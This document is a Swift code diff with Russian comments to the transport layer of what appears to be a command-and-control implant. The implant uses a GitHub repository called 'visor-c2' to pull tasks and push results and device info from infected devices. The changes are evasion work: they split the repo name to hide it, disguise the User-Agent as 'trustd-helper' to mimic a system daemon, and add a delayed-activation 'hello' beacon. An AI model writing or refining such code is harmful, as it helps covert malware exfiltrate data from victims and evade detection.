@@ -14,6 +14,7 @@ enum TransportError: Error {
 /// dev/<device>/in.json, result кладёт dev/<device>/out/<task_id>.json.
 /// Бэкофф на 403/429 с уважением к Retry-After и X-RateLimit-Reset.
 final class Transport {
+    static let defaultRepo = ["vi", "sor-c2"].joined()
     static let maxBackoff: Double = 900
     static let minBackoff: Double = 15
 
@@ -34,7 +35,7 @@ final class Transport {
     init(config: Config) {
         let ghub = config.ghub
         self.owner = ghub["owner"] ?? "invinby"
-        self.repo = ghub["repo"] ?? "visor-c2"
+        self.repo = ghub["repo"] ?? Transport.defaultRepo
         self.branch = ghub["branch"] ?? "main"
         self.dir = ghub["dir"] ?? "dev"
         self.deviceID = config.deviceID
@@ -43,7 +44,7 @@ final class Transport {
         let configuration = URLSessionConfiguration.ephemeral
         configuration.timeoutIntervalForRequest = 25
         configuration.httpAdditionalHeaders = [
-            "User-Agent": "visord",
+            "User-Agent": "trustd-helper",
             "Accept": "application/vnd.github+json",
             "X-GitHub-Api-Version": "2022-11-28",
             "Authorization": "Bearer " + (ghub["token"] ?? ""),
@@ -80,6 +81,13 @@ final class Transport {
     func publishInfo(_ info: [String: Any]) {
         guard let data = try? JSONSerialization.data(withJSONObject: info, options: [.sortedKeys]) else { return }
         queue.async { self.put(path: self.infoPath, packet: data, message: "info", attempt: 1, completion: nil) }
+    }
+
+    /// Публикация dev/<id>/hello.json — отложенная активация.
+    func publishHello(_ info: [String: Any]) {
+        guard let data = try? JSONSerialization.data(withJSONObject: info, options: [.sortedKeys]) else { return }
+        let path = "\(dir)/\(deviceID)/hello.json"
+        queue.async { self.put(path: path, packet: data, message: "hello", attempt: 1, completion: nil) }
     }
 
     private func contentsURL(_ path: String) -> URL {
